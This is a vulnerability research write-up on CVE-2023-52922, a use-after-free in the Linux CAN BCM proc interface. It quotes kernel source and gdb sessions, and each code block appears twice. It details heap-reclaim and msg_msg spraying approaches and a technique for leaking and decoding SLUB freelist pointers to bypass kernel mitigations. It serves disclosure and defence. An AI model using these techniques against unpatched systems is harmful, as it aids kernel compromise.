@@ -1,0 +1,1209 @@
+# Use-after-free vulnerability in the CAN BCM subsystem leading to information disclosure (CVE-2023-52922)
+
+Posted on [June 9, 2025August 21, 2026](https://allelesecurity.com/uaf-can-bcm/) by [Allele Security Intelligence](https://allelesecurity.com/author/alleleintelligence/) in [Research](https://allelesecurity.com/category/research/)
+
+Para acessar esta postagem em português, [clique aqui](https://allelesecurity.com/uaf-can-bcm-pt/).
+
+In 2024, our research team noticed and wrote proofs of concept for a use-after-free vulnerability affecting the latest Red Hat Enterprise Linux 9 (RHEL 9). At the time, kernel version 5.14.0-503.15.1.el9_5. The vulnerability was fixed in the Linux kernel upstream on July 17, 2023 [[1]](#%5B1%5D)[[2]](#%5B2%5D). After we reported it, the fix was backported to Red Hat Enterprise Linux 9 on March 11, 2025 [[3]](#%5B3%5D), in the kernel version 5.14.0-503.31.1.el9_5.
+
+We reported it to Red Hat on July 16, 2024, and they replied that upstream declined to issue a CVE and asked us for the proof of concept we had mentioned during the first contact. After sending a detailed report including a proof of concept, the CVE-2023-52922 [[4]](#%5B4%5D) was assigned. This blog post also highlights a potential pattern that has been present in the CAN BCM subsystem, as at least another issue has already been reported and fixed.
+
+This vulnerability allows unprivileged users to read data from kernel space, which could be used to disclose sensitive information and bypass security mitigations enabled by default in the affected systems.
+
+As is widely known, many network protocols create proc entries. For CAN BCM, these entries are located at `/proc/net/can-bcm/[ENTRY]` and can be read using the `read()` system call. However, suppose a socket with a given entry [ENTRY] is read and concurrently released with close(). In that case, the objects to be printed out can be freed while the function reading them is still executing, leading to use-after-free scenarios. This happens because `bcm_release()` first calls `bcm_remove_op()` on items on the lists `bo->tx_ops` and `bo->rx_ops` and then calls `remove_proc_entry()` to delete the proc entry, creating a time window that allows `bcm_proc_show()` to read freed objects.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+1488 static int bcm_release(struct socket *sock)
+1489 {
+1490         struct sock *sk = sock->sk;
+1492         struct bcm_sock *bo;
+1493         struct bcm_op *op, *next;
+...
+1499         bo = bcm_sk(sk);
+...
+1514         list_for_each_entry_safe(op, next, &bo->tx_ops, list)
+1515                 bcm_remove_op(op);
+...
+1517         list_for_each_entry_safe(op, next, &bo->rx_ops, list) {
+...
+1522                 if (op->ifindex) {
+...
+1528                         if (op->rx_reg_dev) {
+1529                                 struct net_device *dev;
+1530 
+1531                                 dev = dev_get_by_index(net, op->ifindex);
+1532                                 if (dev) {
+1533                                         bcm_rx_unreg(dev, op);
+1534                                         dev_put(dev);
+1535                                 }
+1536                         }
+1537                 } else
+...
+1542         }
+...
+1546         list_for_each_entry_safe(op, next, &bo->rx_ops, list)
+1547                 bcm_remove_op(op);
+...
+1551         if (net->can.bcmproc_dir && bo->bcm_proc_read)
+1552                 remove_proc_entry(bo->procname, net->can.bcmproc_dir);
+...
+1568 }
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+1488 static int bcm_release(struct socket *sock)
+1489 {
+1490         struct sock *sk = sock->sk;
+1492         struct bcm_sock *bo;
+1493         struct bcm_op *op, *next;
+...
+1499         bo = bcm_sk(sk);
+...
+1514         list_for_each_entry_safe(op, next, &bo->tx_ops, list)
+1515                 bcm_remove_op(op);
+...
+1517         list_for_each_entry_safe(op, next, &bo->rx_ops, list) {
+...
+1522                 if (op->ifindex) {
+...
+1528                         if (op->rx_reg_dev) {
+1529                                 struct net_device *dev;
+1530 
+1531                                 dev = dev_get_by_index(net, op->ifindex);
+1532                                 if (dev) {
+1533                                         bcm_rx_unreg(dev, op);
+1534                                         dev_put(dev);
+1535                                 }
+1536                         }
+1537                 } else
+...
+1542         }
+...
+1546         list_for_each_entry_safe(op, next, &bo->rx_ops, list)
+1547                 bcm_remove_op(op);
+...
+1551         if (net->can.bcmproc_dir && bo->bcm_proc_read)
+1552                 remove_proc_entry(bo->procname, net->can.bcmproc_dir);
+...
+1568 }
+---
+```
+
+The `bcm_remove_op()` frees the object `struct bcm_op` received as argument.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+726 static void bcm_remove_op(struct bcm_op *op)
+727 {
+728         hrtimer_cancel(&op->timer);
+729         hrtimer_cancel(&op->thrtimer);
+730 
+731         if ((op->frames) && (op->frames != &op->sframe))
+732                 kfree(op->frames);
+733 
+734         if ((op->last_frames) && (op->last_frames != &op->last_sframe))
+735                 kfree(op->last_frames);
+736 
+737         kfree(op);
+738 }
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+726 static void bcm_remove_op(struct bcm_op *op)
+727 {
+728         hrtimer_cancel(&op->timer);
+729         hrtimer_cancel(&op->thrtimer);
+730 
+731         if ((op->frames) && (op->frames != &op->sframe))
+732                 kfree(op->frames);
+733 
+734         if ((op->last_frames) && (op->last_frames != &op->last_sframe))
+735                 kfree(op->last_frames);
+736 
+737         kfree(op);
+738 }
+---
+```
+
+Then, after releasing `struct bcm_op` objects in `bo->tx_ops` and `bo->rx_ops` and before removing the proc entry, both in `bcm_release()`, an execution of `bcm_proc_show()` could consume the freed objects in these lists and print out values from `struct bcm_op` objects, causing use-after-free reads.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+192 static int bcm_proc_show(struct seq_file *m, void *v)
+193 {
+194         char ifname[IFNAMSIZ];
+195         struct net *net = m->private;
+196         struct sock *sk = (struct sock *)pde_data(m->file->f_inode);
+197         struct bcm_sock *bo = bcm_sk(sk);
+198         struct bcm_op *op;
+...
+207         list_for_each_entry(op, &bo->rx_ops, list) {
+208 
+209                 unsigned long reduction;
+...
+212                 if (!op->frames_abs)
+213                         continue;
+...
+215                 seq_printf(m, "rx_op: %03X %-5s ", op->can_id,
+216                            bcm_proc_getifname(net, ifname, op->ifindex));
+...
+218                 if (op->flags & CAN_FD_FRAME)
+219                         seq_printf(m, "(%u)", op->nframes);
+220                 else
+221                         seq_printf(m, "[%u]", op->nframes);
+...
+223                 seq_printf(m, "%c ", (op->flags & RX_CHECK_DLC) ? 'd' : ' ');
+...
+225                 if (op->kt_ival1)
+226                         seq_printf(m, "timeo=%lld ",
+227                                    (long long)ktime_to_us(op->kt_ival1));
+...
+229                 if (op->kt_ival2)
+230                         seq_printf(m, "thr=%lld ",
+231                                    (long long)ktime_to_us(op->kt_ival2));
+...
+233                 seq_printf(m, "# recv %ld (%ld) => reduction: ",
+234                            op->frames_filtered, op->frames_abs);
+...
+236                 reduction = 100 - (op->frames_filtered * 100) / op->frames_abs;
+...
+238                 seq_printf(m, "%s%ld%%\n",
+239                            (reduction == 100) ? "near " : "", reduction);
+240         }
+...
+242         list_for_each_entry(op, &bo->tx_ops, list) {
+...
+244                 seq_printf(m, "tx_op: %03X %s ", op->can_id,
+245                            bcm_proc_getifname(net, ifname, op->ifindex));
+...
+247                 if (op->flags & CAN_FD_FRAME)
+248                         seq_printf(m, "(%u) ", op->nframes);
+249                 else
+250                         seq_printf(m, "[%u] ", op->nframes);
+...
+252                 if (op->kt_ival1)
+253                         seq_printf(m, "t1=%lld ",
+254                                    (long long)ktime_to_us(op->kt_ival1));
+...
+256                 if (op->kt_ival2)
+257                         seq_printf(m, "t2=%lld ",
+258                                    (long long)ktime_to_us(op->kt_ival2));
+...
+260                 seq_printf(m, "# sent %ld\n", op->frames_abs);
+261         }
+...
+263         return 0;
+264 }
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+192 static int bcm_proc_show(struct seq_file *m, void *v)
+193 {
+194         char ifname[IFNAMSIZ];
+195         struct net *net = m->private;
+196         struct sock *sk = (struct sock *)pde_data(m->file->f_inode);
+197         struct bcm_sock *bo = bcm_sk(sk);
+198         struct bcm_op *op;
+...
+207         list_for_each_entry(op, &bo->rx_ops, list) {
+208 
+209                 unsigned long reduction;
+...
+212                 if (!op->frames_abs)
+213                         continue;
+...
+215                 seq_printf(m, "rx_op: %03X %-5s ", op->can_id,
+216                            bcm_proc_getifname(net, ifname, op->ifindex));
+...
+218                 if (op->flags & CAN_FD_FRAME)
+219                         seq_printf(m, "(%u)", op->nframes);
+220                 else
+221                         seq_printf(m, "[%u]", op->nframes);
+...
+223                 seq_printf(m, "%c ", (op->flags & RX_CHECK_DLC) ? 'd' : ' ');
+...
+225                 if (op->kt_ival1)
+226                         seq_printf(m, "timeo=%lld ",
+227                                    (long long)ktime_to_us(op->kt_ival1));
+...
+229                 if (op->kt_ival2)
+230                         seq_printf(m, "thr=%lld ",
+231                                    (long long)ktime_to_us(op->kt_ival2));
+...
+233                 seq_printf(m, "# recv %ld (%ld) => reduction: ",
+234                            op->frames_filtered, op->frames_abs);
+...
+236                 reduction = 100 - (op->frames_filtered * 100) / op->frames_abs;
+...
+238                 seq_printf(m, "%s%ld%%\n",
+239                            (reduction == 100) ? "near " : "", reduction);
+240         }
+...
+242         list_for_each_entry(op, &bo->tx_ops, list) {
+...
+244                 seq_printf(m, "tx_op: %03X %s ", op->can_id,
+245                            bcm_proc_getifname(net, ifname, op->ifindex));
+...
+247                 if (op->flags & CAN_FD_FRAME)
+248                         seq_printf(m, "(%u) ", op->nframes);
+249                 else
+250                         seq_printf(m, "[%u] ", op->nframes);
+...
+252                 if (op->kt_ival1)
+253                         seq_printf(m, "t1=%lld ",
+254                                    (long long)ktime_to_us(op->kt_ival1));
+...
+256                 if (op->kt_ival2)
+257                         seq_printf(m, "t2=%lld ",
+258                                    (long long)ktime_to_us(op->kt_ival2));
+...
+260                 seq_printf(m, "# sent %ld\n", op->frames_abs);
+261         }
+...
+263         return 0;
+264 }
+---
+```
+
+## Exploitation
+
+The target system must have a CAN network interface to abuse this vulnerability. However, this requirement is met through unprivileged `user` and `net` namespaces, making them the only capabilities needed to abuse it. Once there is a CAN interface, we have to create a socket, connect to it, and send a message. This creates the proc entry and populates the lists `bo->rx_ops` and/or `bo->tx_ops`.
+
+An important observation about RHEL 8 is that, despite the vulnerable piece of code being present at least up to the release `4.18.0-553.44.1.el8_10`, we cannot trigger the vulnerability since its kernel does not support Virtual CAN tunnels cross-namespace communication (VXCAN).
+
+Red Hat Enterprise Linux 8
+
+ShellSession
+
+```
+[user@rhel8 ~]$ cat /boot/config-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+# CONFIG_CAN_VXCAN is not set
+[user@rhel8 ~]$ rpm -ql kernel-modules-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+[user@rhel8 ~]$ rpm -ql kernel-modules-extra-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+[user@rhel8 ~]$
+```
+
+```
+[user@rhel8 ~]$ cat /boot/config-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+# CONFIG_CAN_VXCAN is not set
+[user@rhel8 ~]$ rpm -ql kernel-modules-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+[user@rhel8 ~]$ rpm -ql kernel-modules-extra-4.18.0-553.30.1.el8_10.x86_64 | grep -i vxcan
+[user@rhel8 ~]$
+```
+
+Red Hat Enterprise Linux 9
+
+ShellSession
+
+```
+[user@rhel9 ~]$ cat /boot/config-5.14.0-503.15.1.el9_5.x86_64 | grep -i vxcan
+CONFIG_CAN_VXCAN=m
+[user@rhel9 ~]$ rpm -ql kernel-modules-5.14.0-503.15.1.el9_5.x86_64 | grep -i vxcan
+/lib/modules/5.14.0-503.15.1.el9_5.x86_64/kernel/drivers/net/can/vxcan.ko.xz
+[user@rhel9 ~]$
+```
+
+```
+[user@rhel9 ~]$ cat /boot/config-5.14.0-503.15.1.el9_5.x86_64 | grep -i vxcan
+CONFIG_CAN_VXCAN=m
+[user@rhel9 ~]$ rpm -ql kernel-modules-5.14.0-503.15.1.el9_5.x86_64 | grep -i vxcan
+/lib/modules/5.14.0-503.15.1.el9_5.x86_64/kernel/drivers/net/can/vxcan.ko.xz
+[user@rhel9 ~]$
+```
+
+Looking at the code to find the SLUB cache in which the affected object is allocated, we see `struct bcm_op` objects is 472 bytes long. Then, it’s allocated from kmalloc-512 cache.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+167 #define OPSIZ sizeof(struct bcm_op)
+...
+848 static int bcm_tx_setup(struct bcm_msg_head *msg_head, struct msghdr *msg,
+849                         int ifindex, struct sock *sk)
+850 {
+...
+909                 op = kzalloc(OPSIZ, GFP_KERNEL);
+910                 if (!op)
+911                         return -ENOMEM;
+...
+1018 }
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+167 #define OPSIZ sizeof(struct bcm_op)
+...
+848 static int bcm_tx_setup(struct bcm_msg_head *msg_head, struct msghdr *msg,
+849                         int ifindex, struct sock *sk)
+850 {
+...
+909                 op = kzalloc(OPSIZ, GFP_KERNEL);
+910                 if (!op)
+911                         return -ENOMEM;
+...
+1018 }
+---
+```
+
+ShellSession
+
+```
+(gdb) ptype/o struct bcm_op
+/* offset      |    size */  type = struct bcm_op {
+...
+/*    256      |       8 */    ktime_t kt_ival2;
+...
+                               /* total size (bytes):  472 */
+                             }
+(gdb) 
+```
+
+```
+(gdb) ptype/o struct bcm_op
+/* offset      |    size */  type = struct bcm_op {
+...
+/*    256      |       8 */    ktime_t kt_ival2;
+...
+                               /* total size (bytes):  472 */
+                             }
+(gdb) 
+```
+
+We tried the following three different approaches to leverage the vulnerability’s impact:
+
+1.  Reclaim the SLUB object as an object that the user has control over offset `0`.
+2.  Reclaim the SLUB object as an object that results in a loop, and turn the system into an inoperative state.
+3.  Leak the encoded freelist pointers of freed objects.
+
+#### Reclaim the SLUB object as an object that the user has control over offset `0`.
+
+For the first approach, we can dereference an arbitrary pointer by reallocating the freed object through the VSOCK networking protocol and `sendmsg()` system call. We initially used the keyring subsystem, but later had to change to another technique to achieve greater reliability. To achieve that, we replicated the structure `struct bcm_op` in user space and set up the pointer `->next` of the list at the beginning of the object to an arbitrary value (0x4142434445464748).
+
+ShellSession
+
+```
+(gdb) ptype/o struct bcm_op
+/* offset      |    size */  type = struct bcm_op {
+/*      0      |      16 */    struct list_head {
+/*      0      |       8 */        struct list_head *next;
+/*      8      |       8 */        struct list_head *prev;
+
+                                   /* total size (bytes):   16 */
+                               } list;
+...
+                               /* total size (bytes):  472 */
+                             }
+(gdb) 
+```
+
+```
+(gdb) ptype/o struct bcm_op
+/* offset      |    size */  type = struct bcm_op {
+/*      0      |      16 */    struct list_head {
+/*      0      |       8 */        struct list_head *next;
+/*      8      |       8 */        struct list_head *prev;
+
+                                   /* total size (bytes):   16 */
+                               } list;
+...
+                               /* total size (bytes):  472 */
+                             }
+(gdb) 
+```
+
+After that, we use this replicated object as the payload argument to the `sendmsg()` system call. Then, when `bcm_proc_show()` fetches the next item of the list `bo->tx_ops`, it obtains the object with our content and an arbitrary address at the offset `0`. A general protection fault happens when this object is dereferenced in `list_for_each_entry()` to get the next object to print out information to the user.
+
+ShellSession
+
+```
+general protection fault, probably for non-canonical address 0x4142434445464748: 0000 [#5] PREEMPT SMP NOPTI
+```
+
+```
+general protection fault, probably for non-canonical address 0x4142434445464748: 0000 [#5] PREEMPT SMP NOPTI
+```
+
+We couldn’t leak kernel data reliably using this approach because we didn’t find a way to obtain the head of the lists `bo->rx_ops` or `bo->tx_ops` without depending on another vulnerability. Consequently, we couldn’t break the `list_for_each_entry()` loop and gracefully return from `bcm_proc_show()`, exposing leaked data to the user.
+
+#### Reclaim the SLUB object as an object that results in a loop, and turn the system into an inoperative state.
+
+In the second approach,  we performed a cross-cache reallocation using System V IPC message queue objects. By allocating `struct msg_msg` objects, since they also have a list, called `m_list`, at their beginning and their size is user-controllable, we can reclaim the freed object with a valid object as the next pointer. But as it is different from &`bo->rx_ops` and &`bo->tx_ops`, the head of the lists, it doesn’t end the `list_for_each_entry()` loop, triggering an infinite loop.
+
+ShellSession
+
+```
+(gdb) ptype/ox struct msg_msg
+/* offset      |    size */  type = struct msg_msg {
+/* 0x0000      |  0x0010 */    struct list_head {
+/* 0x0000      |  0x0008 */        struct list_head *next;
+/* 0x0008      |  0x0008 */        struct list_head *prev;
+
+                                   /* total size (bytes):   16 */
+                               } m_list;
+/* 0x0010      |  0x0008 */    long m_type;
+/* 0x0018      |  0x0008 */    size_t m_ts;
+/* 0x0020      |  0x0008 */    struct msg_msgseg *next;
+/* 0x0028      |  0x0008 */    void *security;
+
+                               /* total size (bytes):   48 */
+                             }
+(gdb)
+```
+
+```
+(gdb) ptype/ox struct msg_msg
+/* offset      |    size */  type = struct msg_msg {
+/* 0x0000      |  0x0010 */    struct list_head {
+/* 0x0000      |  0x0008 */        struct list_head *next;
+/* 0x0008      |  0x0008 */        struct list_head *prev;
+
+                                   /* total size (bytes):   16 */
+                               } m_list;
+/* 0x0010      |  0x0008 */    long m_type;
+/* 0x0018      |  0x0008 */    size_t m_ts;
+/* 0x0020      |  0x0008 */    struct msg_msgseg *next;
+/* 0x0028      |  0x0008 */    void *security;
+
+                               /* total size (bytes):   48 */
+                             }
+(gdb)
+```
+
+As `struct msg_msg` objects are created using the flag `GFP_KERNEL_ACCOUNT`, the slab behind the freed object moves from `kmalloc-512` to `kmalloc-cg-n` cache, with ‘`n'` being controllable by the user.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/ipc/msgutil.c
+---
+46 static struct msg_msg *alloc_msg(size_t len)
+47 {
+48         struct msg_msg *msg;
+49         struct msg_msgseg **pseg;
+50         size_t alen;
+51 
+52         alen = min(len, DATALEN_MSG);
+53         msg = kmalloc(sizeof(*msg) + alen, GFP_KERNEL_ACCOUNT);
+54         if (msg == NULL)
+55                 return NULL;
+...
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/ipc/msgutil.c
+---
+46 static struct msg_msg *alloc_msg(size_t len)
+47 {
+48         struct msg_msg *msg;
+49         struct msg_msgseg **pseg;
+50         size_t alen;
+51 
+52         alen = min(len, DATALEN_MSG);
+53         msg = kmalloc(sizeof(*msg) + alen, GFP_KERNEL_ACCOUNT);
+54         if (msg == NULL)
+55                 return NULL;
+...
+---
+```
+
+For that, we craft a message buffer `struct msg`_msg objects while `bcm_release()` is freeing a `struct bcm_op` object with `bcm_remove_op()`. Then, when `bcm_proc_show()` tries to read the proc entry from the freed and reclaimed object, we find one of our tainted `struct msg`_msg objects since we have marked them with `0x5152535455565758` in `msg.mtype` and `0x5a` (`Z`) in `msg.mtext`. We notice this behavior through debugging. But, once again, we couldn’t leak this content because we didn’t find a reliable way to break the `list_for_each_entry()` loop in `bcm_proc_show()`. Therefore, the impact of this approach is an infinite loop in `list_for_each_entry()`, which results in warnings in the kernel’s message buffer. An example of the `struct msg`_msg object being used by bcm_proc_show() is shown below.
+
+ShellSession
+
+```
+(gdb) x/10gx $rbx
+0xffff888025633a00:	0xffff888025632600	0xffff888025632e00
+0xffff888025633a10:	0x5152535455565758	0x00000000000001d0
+0xffff888025633a20:	0x0000000000000000	0xffff88800b8ca4f0
+0xffff888025633a30:	0x5a5a5a5a5a5a5a5a	0x5a5a5a5a5a5a5a5a
+0xffff888025633a40:	0x5a5a5a5a5a5a5a5a	0x5a5a5a5a5a5a5a5a
+(gdb) x/s 0xffff888025633a30
+0xffff888025633a30:	'Z' ...
+(gdb)
+```
+
+```
+(gdb) x/10gx $rbx
+0xffff888025633a00:	0xffff888025632600	0xffff888025632e00
+0xffff888025633a10:	0x5152535455565758	0x00000000000001d0
+0xffff888025633a20:	0x0000000000000000	0xffff88800b8ca4f0
+0xffff888025633a30:	0x5a5a5a5a5a5a5a5a	0x5a5a5a5a5a5a5a5a
+0xffff888025633a40:	0x5a5a5a5a5a5a5a5a	0x5a5a5a5a5a5a5a5a
+(gdb) x/s 0xffff888025633a30
+0xffff888025633a30:	'Z' ...
+(gdb)
+```
+
+#### Leak the encoded freelist pointers of freed objects
+
+In the third approach, we take into account a fortunate coincidence. One of the values printed by `bcm_proc_show()`, precisely `kt_ival2`, is placed exactly at the middle of a `struct bcm_op` object. Adding it to the fact that encoded freelist pointers are also placed in the middle of cache objects [[5]](#%5B5%5D), we can disclose it simply by reading a proc entry if the freed object hasn’t been reclaimed yet.
+
+The following GDB output shows the assembly code of a validation made over `kt_ival2`. However, the `struct bcm_op` object was freed. So what happens is a validation over the encoded freelist pointer, which will be printed out to the user via `seq_printf()`:
+
+ShellSession
+
+```
+Thread 2 hit Breakpoint 2, bcm_proc_show (m=0xffff88800bb59d98, v=<optimized out>) at net/can/bcm.c:256
+256                     if (op->kt_ival2)
+=> 0xffffffffc0c396b5 <bcm_proc_show+837>:      48 8b 8b 00 01 00 00    mov    0x100(%rbx),%rcx
+   0xffffffffc0c396bc <bcm_proc_show+844>:      48 85 c9                test   %rcx,%rcx
+   0xffffffffc0c396bf <bcm_proc_show+847>:      0f 84 54 ff ff ff       je     0xffffffffc0c39619 <bcm_proc_show+681>
+(gdb) ni
+0xffffffffc0c396bc      256                     if (op->kt_ival2)
+=> 0xffffffffc0c396bc <bcm_proc_show+844>:      48 85 c9                test   %rcx,%rcx
+   0xffffffffc0c396bf <bcm_proc_show+847>:      0f 84 54 ff ff ff       je     0xffffffffc0c39619 <bcm_proc_show+681>
+(gdb) i r rcx
+rcx            0x690b907561538eac  0x690b907561538eac
+(gdb)
+```
+
+```
+Thread 2 hit Breakpoint 2, bcm_proc_show (m=0xffff88800bb59d98, v=<optimized out>) at net/can/bcm.c:256
+256                     if (op->kt_ival2)
+=> 0xffffffffc0c396b5 <bcm_proc_show+837>:      48 8b 8b 00 01 00 00    mov    0x100(%rbx),%rcx
+   0xffffffffc0c396bc <bcm_proc_show+844>:      48 85 c9                test   %rcx,%rcx
+   0xffffffffc0c396bf <bcm_proc_show+847>:      0f 84 54 ff ff ff       je     0xffffffffc0c39619 <bcm_proc_show+681>
+(gdb) ni
+0xffffffffc0c396bc      256                     if (op->kt_ival2)
+=> 0xffffffffc0c396bc <bcm_proc_show+844>:      48 85 c9                test   %rcx,%rcx
+   0xffffffffc0c396bf <bcm_proc_show+847>:      0f 84 54 ff ff ff       je     0xffffffffc0c39619 <bcm_proc_show+681>
+(gdb) i r rcx
+rcx            0x690b907561538eac  0x690b907561538eac
+(gdb)
+```
+
+Investigating the kmalloc-512 cache to ensure that the value is an encoded freelist pointer, we check the cache’s freelist and access the value in the middle of its first object. We can confirm the value `0x690b907561538eac` is in the middle of the object (offset 256). It is an encoded freelist pointer, as it is shown decoding it and obtaining the next freed object from the freelist.
+
+ShellSession
+
+```
+(gdb) slabcaches "kmalloc-512"
+SLUB configured
+Object:         0xffff888004441a00
+Name:           kmalloc-512
+Size:           512
+Object size:    512
+Offset:         256
+Refcount:       -1
+Ctor:           (nil)
+Inuse:          512
+Align:          512
+Random:         0x964d31f0e4f2c753
+CPU slab:       0x39140
+CPU partial:    52
+Flags:          0x40001000
+Min partial:    5
+Alloc flags:    0x40000
+List:           0xffff888004441a68
+Node:           0xffff888004441ad8
+(gdb) printkmemcachecpu 0 0x39140
+Object:         0xffff88807fc39140
+Freelist:       0xffff88800529b800
+TID:            30097408
+(gdb) freelistwalk 0xffff88800529b800 256 0x964d31f0e4f2c753
+Freelist pointer: 0xffff88800529b800
+Freelist pointer: 0xffff88800529b600
+Freelist pointer: 0xffff88800529ac00
+Freelist pointer: 0xffff88800529be00
+Freelist count: 4
+(gdb) x/2gx 0xffff88800529b800 + 256
+0xffff88800529b900:     0x690b907561538eac      0x0000000000000000
+(gdb) p/x 0x690b907561538eac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529b800 + 256)
+$20 = 0xffff88800529b600
+(gdb) x/2gx 0xffff88800529b600 + 256
+0xffff88800529b700:     0x69059075615394ac      0x0000000002000000
+(gdb) p/x 0x69059075615394ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529b600 + 256)
+$21 = 0xffff88800529ac00
+(gdb) x/2gx 0xffff88800529ac00 + 256
+0xffff88800529ad00:     0x691f9075615386ac      0x0000000002000000
+(gdb) p/x 0x691f9075615386ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529ac00 + 256)
+$23 = 0xffff88800529be00
+(gdb) x/2gx 0xffff88800529be00 + 256
+0xffff88800529bf00:     0x96f218f5647a38ac      0x0000000002000000
+(gdb) p/x 0x96f218f5647a38ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$24 = 0x0
+(gdb)
+```
+
+```
+(gdb) slabcaches "kmalloc-512"
+SLUB configured
+Object:         0xffff888004441a00
+Name:           kmalloc-512
+Size:           512
+Object size:    512
+Offset:         256
+Refcount:       -1
+Ctor:           (nil)
+Inuse:          512
+Align:          512
+Random:         0x964d31f0e4f2c753
+CPU slab:       0x39140
+CPU partial:    52
+Flags:          0x40001000
+Min partial:    5
+Alloc flags:    0x40000
+List:           0xffff888004441a68
+Node:           0xffff888004441ad8
+(gdb) printkmemcachecpu 0 0x39140
+Object:         0xffff88807fc39140
+Freelist:       0xffff88800529b800
+TID:            30097408
+(gdb) freelistwalk 0xffff88800529b800 256 0x964d31f0e4f2c753
+Freelist pointer: 0xffff88800529b800
+Freelist pointer: 0xffff88800529b600
+Freelist pointer: 0xffff88800529ac00
+Freelist pointer: 0xffff88800529be00
+Freelist count: 4
+(gdb) x/2gx 0xffff88800529b800 + 256
+0xffff88800529b900:     0x690b907561538eac      0x0000000000000000
+(gdb) p/x 0x690b907561538eac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529b800 + 256)
+$20 = 0xffff88800529b600
+(gdb) x/2gx 0xffff88800529b600 + 256
+0xffff88800529b700:     0x69059075615394ac      0x0000000002000000
+(gdb) p/x 0x69059075615394ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529b600 + 256)
+$21 = 0xffff88800529ac00
+(gdb) x/2gx 0xffff88800529ac00 + 256
+0xffff88800529ad00:     0x691f9075615386ac      0x0000000002000000
+(gdb) p/x 0x691f9075615386ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529ac00 + 256)
+$23 = 0xffff88800529be00
+(gdb) x/2gx 0xffff88800529be00 + 256
+0xffff88800529bf00:     0x96f218f5647a38ac      0x0000000002000000
+(gdb) p/x 0x96f218f5647a38ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$24 = 0x0
+(gdb)
+```
+
+However, the value printed out to the user is not the encoded freelist pointer directly. It is passed into `ktime_to_us()` before being printed out. This function divides the value by `1000`. We can then use the demonstration above to see the value that is printed to the user and what will be obtained when an attempt to recovery the value is done. As shown below, some bits might be lost due to the division.
+
+ShellSession
+
+```
+(gdb) p 0x690b907561538eac / 1000
+$25 = 0x1ae43d8eb077b1
+(gdb) p 0x1ae43d8eb077b1 * 1000
+$26 = 0x690b907561538b68
+(gdb) print/d 0x690b907561538eac - 0x690b907561538b68
+$27 = 836
+(gdb) print/x 0x690b907561538eac - 0x690b907561538b68
+$28 = 0x344
+(gdb)
+```
+
+```
+(gdb) p 0x690b907561538eac / 1000
+$25 = 0x1ae43d8eb077b1
+(gdb) p 0x1ae43d8eb077b1 * 1000
+$26 = 0x690b907561538b68
+(gdb) print/d 0x690b907561538eac - 0x690b907561538b68
+$27 = 836
+(gdb) print/x 0x690b907561538eac - 0x690b907561538b68
+$28 = 0x344
+(gdb)
+```
+
+The operation to recovery the encoded freelist pointer from the leaked value resulted in a difference of 836 bytes. The difference varies depending on the encoded freelist pointer and it is different for each object.
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+192 static int bcm_proc_show(struct seq_file *m, void *v)
+193 {
+...
+256                 if (op->kt_ival2)
+257                         seq_printf(m, "t2=%lld ",
+258                                    (long long)ktime_to_us(op->kt_ival2));
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/net/can/bcm.c
+---
+192 static int bcm_proc_show(struct seq_file *m, void *v)
+193 {
+...
+256                 if (op->kt_ival2)
+257                         seq_printf(m, "t2=%lld ",
+258                                    (long long)ktime_to_us(op->kt_ival2));
+---
+```
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/include/linux/ktime.h
+---
+159 static inline s64 ktime_to_us(const ktime_t kt)
+160 {
+161         return ktime_divns(kt, NSEC_PER_USEC);
+162 }
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/include/linux/ktime.h
+---
+159 static inline s64 ktime_to_us(const ktime_t kt)
+160 {
+161         return ktime_divns(kt, NSEC_PER_USEC);
+162 }
+---
+```
+
+C
+
+```
+File: linux-5.14.0-362.13.1.el9_3/include/vdso/time64.h
+---
+...
+  8 #define NSEC_PER_USEC   1000L
+...
+---
+```
+
+```
+File: linux-5.14.0-362.13.1.el9_3/include/vdso/time64.h
+---
+...
+  8 #define NSEC_PER_USEC   1000L
+...
+---
+```
+
+Beyond that, we don’t find restrictions forbidding multiple exploitation of the vulnerability, resulting in the leak of the whole freelist chain or at least several objects.
+
+## LEVERAGING THE IMPACT
+
+Since the vulnerability allows us to leak the whole encoded freelist pointers of the slab, due to the lack of mechanisms to avoid multiple exploitation, we obtained two interesting results. The first allows us to craft an encoded freelist pointer decoding to any address we want, and the second enables us to leak the base address of the slab, defeating the randomization of addresses from the physmap/SLUB.
+
+### Crafting an encoded freelist pointer decoding to an arbitrary address
+
+The first result is possible because we obtain the encoded freelist pointer of the last object of the freelist. The last encoded freelist pointer always decodes to NULL, and due to this, the operation is simpler, as demonstrated by Silvio Cesare [[6]](#%5B6%5D) and Zhenpeng Lin [[7]](#%5B7%5D). This could be chained with other vulnerability that allows overwriting the encoded freelist pointer of the object, resulting in an arbitrary write.
+
